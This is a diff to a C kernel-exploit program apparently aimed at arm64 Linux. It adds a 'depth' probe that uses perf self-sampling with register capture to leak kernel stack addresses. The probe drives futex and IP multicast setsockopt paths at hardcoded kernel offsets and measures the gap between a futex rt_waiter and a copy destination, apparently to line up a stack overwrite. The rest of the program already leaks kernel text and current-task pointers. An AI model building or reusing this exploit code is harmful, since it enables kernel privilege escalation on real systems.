@@ -18,12 +18,15 @@
 #include <errno.h>
 #include <fcntl.h>
 #include <linux/perf_event.h>
+#include <linux/futex.h>
+#include <netinet/in.h>
 #include <stdint.h>
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
 #include <sys/ioctl.h>
 #include <sys/mman.h>
+#include <sys/socket.h>
 #include <sys/syscall.h>
 #include <sys/types.h>
 #include <time.h>
@@ -86,7 +89,7 @@ static const uint64_t munch_hot[] = {
 #define PROBE_MAX_SAMPLES 300000
 #define PREC_REGS 33
 
-struct prec { uint64_t ip, sp, x8, x19, x20, x25; };
+struct prec { uint64_t ip, sp, x8, x19, x20, x25, x29; };
 
 /* ------------------------------------------------------------------------- */
 /* Minimal self-sampling perf reader                                         */
@@ -136,6 +139,18 @@ static int collect_self(struct prec *out, int max, int mode)
 
     if (mode == 0) {
         for (long i = 0; i < 400000L; i++) syscall(SYS_getppid);
+    } else if (mode == 5) {
+        int fw = 0;
+        for (long i = 0; i < 250000L; i++)
+            syscall(SYS_futex, &fw, FUTEX_WAKE_PRIVATE, 0, NULL, NULL, 0);
+    } else if (mode == 6) {
+        int s = socket(AF_INET, SOCK_DGRAM, 0);
+        unsigned char opt[0x108];
+        memset(opt, 0, sizeof(opt));
+        if (s < 0) { close(fd); return -1; }
+        for (long i = 0; i < 50000L; i++)
+            setsockopt(s, IPPROTO_IP, MCAST_BLOCK_SOURCE, opt, sizeof(opt));
+        close(s);
     } else {
         struct timespec ts;
         ts.tv_sec = 0;
@@ -178,6 +193,7 @@ static int collect_self(struct prec *out, int max, int mode)
             out[n].x19 = regs[19];
             out[n].x20 = regs[20];
             out[n].x25 = regs[25];
+            out[n].x29 = regs[29];
             n++;
         }
         tail += hdr.size;
@@ -476,6 +492,52 @@ static void leak_own_stack(void)
            (unsigned long long)maj, best, ok);
 }
 
+static void add_addr(uint64_t *a, int *c, int *n, uint64_t v)
+{
+    int k;
+    if ((v >> 40) != 0xffffffULL || (v & 7)) return;
+    for (k = 0; k < *n; k++) if (a[k] == v) { c[k]++; return; }
+    if (*n < 32) { a[*n] = v; c[*n] = 1; (*n)++; }
+}
+
+static void depth_probe(uint64_t g_text)
+{
+    enum { N = 300000 };
+    struct prec *rs = malloc((size_t)N * sizeof(*rs));
+    uint64_t wa[32], da[32], wtop = 0, dtop = 0;
+    int wc[32], dc[32], wn = 0, dn = 0, i, n, best;
+    uint64_t lo, hi;
+    if (!rs) return;
+    memset(wc, 0, sizeof(wc)); memset(dc, 0, sizeof(dc));
+    lo = g_text + 0x116858ULL; hi = lo + 0x1988ULL; /* do_futex */
+    n = collect_self(rs, N, 5);
+    for (i = 0; i < n; i++) {
+        if (rs[i].ip < lo + 0x10 || rs[i].ip >= hi) continue;
+        add_addr(wa, wc, &wn, rs[i].x29 - 0xc8ULL); /* inlined rt_waiter */
+    }
+    printf("[depth-futex] samples=%d candidates=%d\n", n, wn);
+    for (best = 0, i = 0; i < wn; i++) {
+        printf("  waiter=0x%llx hits=%d\n", (unsigned long long)wa[i], wc[i]);
+        if (!wtop || wc[i] > best) { wtop = wa[i]; best = wc[i]; }
+    }
+    memset(wc, 0, sizeof(wc)); wn = 0;
+    lo = g_text + 0x125d268ULL; hi = lo + 0x1100ULL; /* do_ip_setsockopt */
+    n = collect_self(rs, N, 6);
+    for (i = 0; i < n; i++) {
+        if (rs[i].ip < lo + 0x10 || rs[i].ip >= hi) continue;
+        add_addr(da, dc, &dn, rs[i].sp + 0x20ULL); /* MCAST copy destination */
+    }
+    printf("[depth-stamp] samples=%d candidates=%d\n", n, dn);
+    for (best = 0, i = 0; i < dn; i++) {
+        printf("  dest=0x%llx hits=%d\n", (unsigned long long)da[i], dc[i]);
+        if (!dtop || dc[i] > best) { dtop = da[i]; best = dc[i]; }
+    }
+    printf("[depth-result] waiter=0x%llx dest=0x%llx waiter-dest=%lld (expected +120 bytes)\n",
+           (unsigned long long)wtop, (unsigned long long)dtop,
+           (long long)(wtop - dtop));
+    free(rs);
+}
+
 int main(int argc, char **argv)
 {
     uint64_t g_text = 0, g_cur = 0;
@@ -492,6 +554,7 @@ int main(int argc, char **argv)
     if (!leak_current_v2(g_text, &g_cur) &&
         !leak_current_cs(g_text, &g_cur)) rc = 3;
     if (argc > 1 && !strcmp(argv[1], "stack")) leak_own_stack();
+    if (argc > 1 && !strcmp(argv[1], "depth")) depth_probe(g_text);
 out:
     printf("=== leak-only result rc=%d text=%s current=%s ===\n", rc,
            g_text ? "leaked" : "not-leaked", g_cur ? "leaked" : "not-leaked");
